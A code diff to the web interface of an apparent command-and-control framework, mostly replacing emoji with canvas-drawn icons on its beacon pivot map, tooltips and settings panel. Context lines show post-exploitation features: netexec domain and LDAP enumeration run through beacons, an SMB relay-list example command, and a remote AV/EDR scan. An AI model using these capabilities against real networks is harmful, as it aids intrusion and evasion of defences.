+    pivotDrawGlobe(ctx, bx + 16, by + 10, 5.5);
+    ctx.fillText(sn.label, bx + 27, by + 14);
 
     const hostCount = pivotNodes.filter(n => n.type === "host" && n.link === sn.beaconId).length;
     ctx.font = "9px " + mono;
@@ -11891,7 +12380,7 @@ function drawPivotFrame(){
       ctx.font = "16px serif";
       ctx.fillStyle = "#fff";
       ctx.textAlign = "center";
-      ctx.fillText("🦝", n.x, n.y + 5);
+      pivotDrawMask(ctx, n.x, n.y, 8);
     } else if(n.type === "beacon"){
       ctx.font = "bold 10px " + mono;
       ctx.fillStyle = "#000";
@@ -11939,6 +12428,52 @@ function drawPivotFrame(){
 
 function pivotScreenToWorld(sx, sy){
   return { x: (sx - pivotPan.x) / pivotZoom, y: (sy - pivotPan.y) / pivotZoom };
+}
+
+// The map is a canvas, so the sprite the rest of the page draws from is
+// of no use here: these two are the same drawings made with 2D calls.
+// They replace a globe emoji on the subnet box and a raccoon emoji on the
+// team-server node, which were painted by the host's emoji font in its own
+// colours and at its own weight -- the one thing a map coloured by node
+// type cannot afford.
+
+/** A meridian ring, in the current strokeStyle. */
+function pivotDrawGlobe(ctx, cx, cy, r){
+  ctx.save();
+  ctx.lineWidth = 1;
+  ctx.strokeStyle = ctx.fillStyle;
+  ctx.beginPath();
+  ctx.arc(cx, cy, r, 0, Math.PI*2);
+  ctx.moveTo(cx - r, cy);
+  ctx.lineTo(cx + r, cy);
+  ctx.stroke();
+  ctx.beginPath();
+  ctx.ellipse(cx, cy, r*0.45, r, 0, 0, Math.PI*2);
+  ctx.stroke();
+  ctx.restore();
+}
+
+/** The raccoon's mask: the band across the eyes, and the eyes. Filled in
+ *  the current fillStyle, so it takes the node's own white. */
+function pivotDrawMask(ctx, cx, cy, w){
+  const h = w * 0.52;
+  ctx.save();
+  ctx.beginPath();
+  ctx.moveTo(cx - w, cy - h*0.9);
+  ctx.quadraticCurveTo(cx, cy - h*1.9, cx + w, cy - h*0.9);
+  ctx.quadraticCurveTo(cx + w*0.55, cy + h*1.1, cx, cy + h*0.5);
+  ctx.quadraticCurveTo(cx - w*0.55, cy + h*1.1, cx - w, cy - h*0.9);
+  ctx.closePath();
+  ctx.fill();
+  ctx.restore();
+  ctx.save();
+  ctx.fillStyle = "rgba(10,13,20,0.9)";
+  [-1, 1].forEach(side => {
+    ctx.beginPath();
+    ctx.ellipse(cx + side*w*0.42, cy - h*0.35, w*0.2, h*0.34, 0, 0, Math.PI*2);
+    ctx.fill();
+  });
+  ctx.restore();
 }
 
 function pivotMouseDown(e){
@@ -12021,7 +12556,7 @@ function showNodeTooltip(node, mx, my){
   if(node.type === "c2"){
     html += '<div class="tt-header"><span class="tt-dot" style="background:#ff1a1a;box-shadow:0 0 6px #ff1a1a"></span>';
     html += '<span class="tt-title">C2 Server</span>';
-    html += '<button class="tt-close" onclick="dismissTooltip()">&#10005;</button></div>';
+    html += '<button class="tt-close" onclick="dismissTooltip()">'+ico("close")+'</button></div>';
     html += '<div class="tt-body">';
     html += '<div class="tt-row"><span class="tt-lbl">Address</span><span class="tt-val">'+esc(window.location.host)+'</span></div>';
     html += '<div class="tt-row"><span class="tt-lbl">Protocol</span><span class="tt-val">'+esc(window.location.protocol.replace(":",""))+'</span></div>';
@@ -12030,7 +12565,7 @@ function showNodeTooltip(node, mx, my){
   } else if(node.type === "beacon"){
     html += '<div class="tt-header"><span class="tt-dot" style="background:'+node.color+';box-shadow:0 0 6px '+node.color+'"></span>';
     html += '<span class="tt-title">'+esc(node.label)+'</span>';
-    html += '<button class="tt-close" onclick="dismissTooltip()">&#10005;</button></div>';
+    html += '<button class="tt-close" onclick="dismissTooltip()">'+ico("close")+'</button></div>';
     html += '<div class="tt-body">';
     const sub = (node.sub||"").split("\n");
     if(sub[0]) html += '<div class="tt-row"><span class="tt-lbl">Identity</span><span class="tt-val">'+esc(sub[0])+'</span></div>';
@@ -12044,7 +12579,7 @@ function showNodeTooltip(node, mx, my){
     const sslPorts = new Set([443,993,995,8443,636,989,990,992,5986,9443]);
     html += '<div class="tt-header"><span class="tt-dot" style="background:'+node.color+';box-shadow:0 0 6px '+node.color+'"></span>';
     html += '<span class="tt-title">'+esc(d.hostname||d.ip)+'</span>';
-    html += '<button class="tt-close" onclick="dismissTooltip()">&#10005;</button></div>';
+    html += '<button class="tt-close" onclick="dismissTooltip()">'+ico("close")+'</button></div>';
     html += '<div class="tt-body">';
     html += '<div class="tt-row"><span class="tt-lbl">IP</span><span class="tt-val">'+esc(d.ip)+'</span></div>';
     if(d.hostname) html += '<div class="tt-row"><span class="tt-lbl">Hostname</span><span class="tt-val">'+esc(d.hostname)+'</span></div>';
@@ -12076,7 +12611,7 @@ function showNodeTooltip(node, mx, my){
           otherBanners.push([port, banner]);
       });
       if(sslBanners.length){
-        html += '<div class="tt-section" style="color:#44ddaa">&#128274; SSL/TLS Certificates</div>';
+        html += '<div class="tt-section" style="color:#44ddaa">'+ico("lock")+' SSL/TLS Certificates</div>';
         sslBanners.forEach(([port, banner]) => {
           html += '<div class="tt-banner ssl"><strong>:'+esc(port)+'</strong> ';
           const parts = banner.split(" | ");
@@ -12111,7 +12646,7 @@ function showNodeTooltip(node, mx, my){
   } else {
     html += '<div class="tt-header"><span class="tt-dot" style="background:'+node.color+'"></span>';
     html += '<span class="tt-title">'+esc(node.label)+'</span>';
-    html += '<button class="tt-close" onclick="dismissTooltip()">&#10005;</button></div>';
+    html += '<button class="tt-close" onclick="dismissTooltip()">'+ico("close")+'</button></div>';
     html += '<div class="tt-body">';
     if(node.sub) html += '<div class="tt-row"><span class="tt-lbl">Info</span><span class="tt-val">'+esc(node.sub)+'</span></div>';
     html += '</div>';
@@ -12246,7 +12781,7 @@ function showNxcMenu(btn){
   html += '<button onclick="nxcTargetRun(\'smb\',\'--groups\')">Domain Groups</button>';
   html += '<button onclick="nxcTargetRun(\'ldap\',\'--active-users\')">Active LDAP Users</button>';
   html += '<div class="nxc-section">AV/EDR Enum (server-side, Impacket)</div>';
-  html += '<button onclick="showAvEnumDialog()">🛡️ Remote AV/EDR Scan</button>';
+  html += '<button onclick="showAvEnumDialog()">'+ico("shield")+' Remote AV/EDR Scan</button>';
   html += '<div class="nxc-section">Custom</div>';
   html += '<div class="nxc-custom"><input id="nxc-custom-args" placeholder="e.g. smb 10.0.0.0/24 --gen-relay-list /tmp/r.txt" style="width:100%"><button onclick="nxcCustomRun()">Run</button></div>';
   html += '<div class="nxc-note">Requires nxc/netexec on beacon host</div>';
@@ -12540,19 +13075,19 @@ async function loadSettings(){
     const listen = proto+"://"+cfg.host+":"+cfg.port;
     const keyStatus = '<span class="cfg-value ok">'+esc(cfg.key_type)+'</span>';
     const sslStatus = cfg.ssl
-      ? '<span class="cfg-value secure">&#128274; Enabled'+(cfg.cert?' ('+esc(cfg.cert)+')':' (self-signed)')+'</span>'
-      : '<span class="cfg-value warn">&#128275; Disabled</span>';
+      ? '<span class="cfg-value secure">'+ico("lock")+' Enabled'+(cfg.cert?' ('+esc(cfg.cert)+')':' (self-signed)')+'</span>'
+      : '<span class="cfg-value warn">'+ico("unlock")+' Disabled</span>';
     const keyPreview = cfg.enc_key.length > 20 ? cfg.enc_key.substring(0,20)+"..." : cfg.enc_key;
 
     body.innerHTML = `
       <div class="cfg-section">
-        <div class="cfg-section-title">&#127760; Network</div>
+        <div class="cfg-section-title">${ico('globe')} Network</div>
         <div class="cfg-row"><span class="cfg-label">Beacons</span><span class="cfg-value">${esc(listen)}</span></div>
         <div class="cfg-row"><span class="cfg-label">SSL/TLS</span>${sslStatus}</div>
         <div class="cfg-row"><span class="cfg-label">GUI</span><span class="cfg-value">${esc(proto+"://"+(cfg.operator_host==="0.0.0.0"?"localhost":cfg.operator_host)+":"+cfg.operator_port)}</span></div>
       </div>
       <div class="cfg-section">
-        <div class="cfg-section-title">&#128274; Security</div>
+        <div class="cfg-section-title">${ico('lock')} Security</div>
         <div class="cfg-row">
           <span class="cfg-label">Encryption</span>${keyStatus}
         </div>
@@ -12568,11 +13103,11 @@ async function loadSettings(){
         </div>
       </div>
       <div class="cfg-section">
-        <div class="cfg-section-title">&#128193; Storage</div>
+        <div class="cfg-section-title">${ico('folder')} Storage</div>
         <div class="cfg-row"><span class="cfg-label">Data Dir</span><span class="cfg-value">${esc(cfg.data_dir)}</span></div>
       </div>
       <div class="cfg-section">
-        <div class="cfg-section-title">&#128202; Statistics</div>
+        <div class="cfg-section-title">${ico('chart')} Statistics</div>
         <div class="cfg-row"><span class="cfg-label">Uptime</span><span class="cfg-uptime">${formatUptime(cfg.uptime)}</span></div>
         <div class="cfg-stats-row">
           <div class="cfg-stat"><span class="num" style="color:var(--green)">${cfg.agents_online}</span> online</div>
